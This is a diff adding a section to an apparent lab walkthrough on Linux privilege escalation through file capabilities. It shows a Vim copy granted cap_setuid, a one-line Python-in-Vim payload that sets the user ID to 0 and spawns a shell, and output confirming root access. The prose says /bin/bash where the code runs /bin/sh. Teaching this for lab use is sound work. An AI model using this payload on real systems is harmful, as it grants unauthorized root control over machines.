@@ -442,3 +442,29 @@ The `cap_setuid+ep` capability allows a binary to change its user ID to any user
 When run as an unprivileged user, `getcap -r /` will generate a huge amount of errors, so it is good practice to redirect the error messages to `/dev/null`.
 
 Please note that neither Vim nor its copy has the SUID bit set. This privilege escalation vector is therefore not discoverable when enumerating files looking for SUID.
+
+```shell-session
+john@capabilities-box:~$ ls -l /usr/bin/vim
+lrwxrwxrwx 1 root root 21 Jun 16 00:43 /usr/bin/vim → /etc/alternatives/vim
+john@capabilities-box:~$ ls -l /home/john/vim
+-rwxr-xr-x 1 root root 2906824 Jun 16 02:06 /home/john/vim
+```
+
+[GTFObins](https://gtfobins.org/#//^capabilities$) has a good list of binaries that can be leveraged for privilege escalation if you find any set capabilities.
+
+Notice that Vim can be used with the following command and payload:
+
+```shell-session
+john@capabilities-box:~$ whoami
+john
+john@capabilities-box:~$ ./vim -c ':py3 import os; os.setuid(0); os.execl("/bin/sh", "sh", "-c", "reset; exec sh")'
+```
+
+The command above uses Vim to run Python code. First, the `os` library is imported. Then, `setuid` is used to set the user ID to 0(root); without this, the next command would be run with the original user ID. Finally, `/bin/bash` is called with root privileges.
+
+```shell-session
+root@capabilities-box:~# id
+uid=0(root) gid=1000(john) groups=1000(john),4(adm),4(cdrom),27(sudo),30(dip),46(plugdev),120(lpadmin),131(lxd),132(sambashare)
+```
+
+Next, you will have to exploit a similar vulnerability on the target system.
